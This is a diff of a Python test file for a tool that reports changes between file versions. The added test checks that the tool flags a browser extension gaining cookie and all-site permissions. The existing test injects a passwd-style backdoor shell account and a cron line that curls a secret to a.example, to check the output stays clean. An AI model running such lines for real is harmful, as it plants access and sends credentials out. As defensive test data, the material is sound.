@@ -83,3 +83,14 @@ def test_page(client):  # noqa: F811
         _name, before, now = dice.choice(list(SAMPLES.values()))
         page = send(client, "/tools/changes", before=broken(before, dice), now=broken(now, dice) + f"\nkim:{SECRET}:1:1::/:/bin/sh\n0 1 * * * curl -u a:{SECRET} http://a.example\n")
         assert page.status_code == 200 and "<script>" not in page.text and SECRET not in page.text
+
+
+def test_two_versions_of_an_extension():
+    from lab.changes_tool import EXTENSION, SAMPLES, look_changes
+    looked = look_changes(*SAMPLES["extension"][1:])
+    names = [c.title for c in looked.new]
+    assert looked.kind == EXTENSION and looked.new[0].severity == "높음"
+    assert {"권한 cookies", "권한 tabs", "사이트 <all_urls>", "코드에 적힌 주소 api.coupon-helper.example", "모든 사이트의 로그인 쿠키를 읽을 수 있음"} <= set(names)
+    assert [c.title for c in looked.changed] == ["이름과 판"] and "조용히" in looked.notes[-1]
+    same = look_changes(SAMPLES["extension"][1], SAMPLES["extension"][1])
+    assert not same.new and not same.notes
